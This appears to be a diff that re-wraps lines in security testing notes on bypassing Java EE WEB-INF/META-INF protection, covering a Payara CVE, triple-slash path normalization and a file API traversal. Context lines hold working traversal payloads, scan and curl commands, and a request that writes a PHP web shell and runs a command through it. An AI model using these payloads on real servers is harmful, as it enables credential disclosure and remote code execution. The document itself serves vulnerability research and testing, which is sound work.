@@ -2,9 +2,12 @@
 
 ## Overview
 
-Java EE/Jakarta EE: `WEB-INF/` and `META-INF/` protected — servlet spec requires HTTP clients never receive direct access. Path normalization flaws + routing misconfigs have repeatedly bypassed this.
+Java EE/Jakarta EE: `WEB-INF/` and `META-INF/` protected — servlet spec requires
+HTTP clients never receive direct access. Path normalization flaws + routing
+misconfigs have repeatedly bypassed this.
 
-Impact: sensitive config disclosure (creds, classes, deployment descriptors) P2 → full RCE P1 when write-capable file API present.
+Impact: sensitive config disclosure (creds, classes, deployment descriptors) P2
+→ full RCE P1 when write-capable file API present.
 
 **Common targets:**
 
@@ -34,16 +37,19 @@ Shodan: `product:"Payara" http.title`
 
 ## Variant 1: Payara Missing-Slash `startsWith()` Bypass (CVE-2022-45129)
 
-**Affected:** Community <6.2022.1, 5.2022.4, 4.1.2.191.38; Enterprise <5.45.0. Fixed Nov 2022.
+**Affected:** Community <6.2022.1, 5.2022.4, 4.1.2.191.38; Enterprise <5.45.0.
+Fixed Nov 2022.
 
-**Root cause:** `StandardContextValve.java` blocks restricted dirs via `startsWith()` only at literal `/`:
+**Root cause:** `StandardContextValve.java` blocks restricted dirs via
+`startsWith()` only at literal `/`:
 
 ```java
 requestPath.toUpperCase().startsWith("/META-INF/", 0)
 requestPath.toUpperCase().startsWith("/WEB-INF/", 0)
 ```
 
-Path beginning `../` not caught. App at root context → `../app/WEB-INF/web.xml` traverses up + back. Check never sees `/WEB-INF/` at position 0 → passes.
+Path beginning `../` not caught. App at root context → `../app/WEB-INF/web.xml`
+traverses up + back. Check never sees `/WEB-INF/` at position 0 → passes.
 
 **Prerequisite:** deployed at root context (`/`).
 
@@ -91,7 +97,9 @@ Content-Type: application/xml
 
 ## Variant 2: Triple-Slash Normalization Bypass
 
-Java app servers (Tomcat, JBoss, GlassFish) may expose `WEB-INF/` when URL routing encounters triple slashes + non-standard path prefix. Container normalizes path differently from access control → restriction skipped.
+Java app servers (Tomcat, JBoss, GlassFish) may expose `WEB-INF/` when URL
+routing encounters triple slashes + non-standard path prefix. Container
+normalizes path differently from access control → restriction skipped.
 
 ```
 https://target.example.com/en-US///WEB-INF/web.xml
@@ -104,9 +112,11 @@ https://target.example.com/en-US///WEB-INF/web.xml.xhtml
 dirb https://target.example.com/ /usr/share/dirb/wordlists/common.txt
 ```
 
-200 on `WEB-INF/web.xml` flags issue. Run Caido active scan — ~40 additional URLs may follow same pattern.
+200 on `WEB-INF/web.xml` flags issue. Run Caido active scan — ~40 additional
+URLs may follow same pattern.
 
-**What gets disclosed:** Java class names + package structure, J2EE JAR library refs, `*.properties` with creds + API keys.
+**What gets disclosed:** Java class names + package structure, J2EE JAR library
+refs, `*.properties` with creds + API keys.
 
 ---
 
@@ -136,7 +146,9 @@ method=writeFile&path=../api/da.php&contents=<?php system($_GET['cmd']); ?>
 GET /api/da.php?cmd=id HTTP/1.1
 ```
 
-Key: `method` = operation selector — read + write share path-resolution. Encryption of uploads doesn't protect against traversal; path validation must apply before processing.
+Key: `method` = operation selector — read + write share path-resolution.
+Encryption of uploads doesn't protect against traversal; path validation must
+apply before processing.
 
 ---
 
@@ -153,8 +165,12 @@ curl -s "https://target.example.com/en-US///WEB-INF/classes/com/example/Config.c
 
 ## Key Takeaways
 
-- `WEB-INF/`/`META-INF/` protection relies on container enforcing restrictions — any normalization gap breaks confidentiality
+- `WEB-INF/`/`META-INF/` protection relies on container enforcing restrictions —
+  any normalization gap breaks confidentiality
 - CVE-2022-45129 = missing-leading-slash flaw in `startsWith()`
-- Triple-slash + locale-prefix bypasses = server-agnostic misconfig; test on any Java app
-- File API → always test read AND write with identical traversal payloads — shared path-resolution = common oversight
-- Standard clients/browsers normalize `../` — use netcat or Caido Replay with normalization disabled
+- Triple-slash + locale-prefix bypasses = server-agnostic misconfig; test on any
+  Java app
+- File API → always test read AND write with identical traversal payloads —
+  shared path-resolution = common oversight
+- Standard clients/browsers normalize `../` — use netcat or Caido Replay with
+  normalization disabled
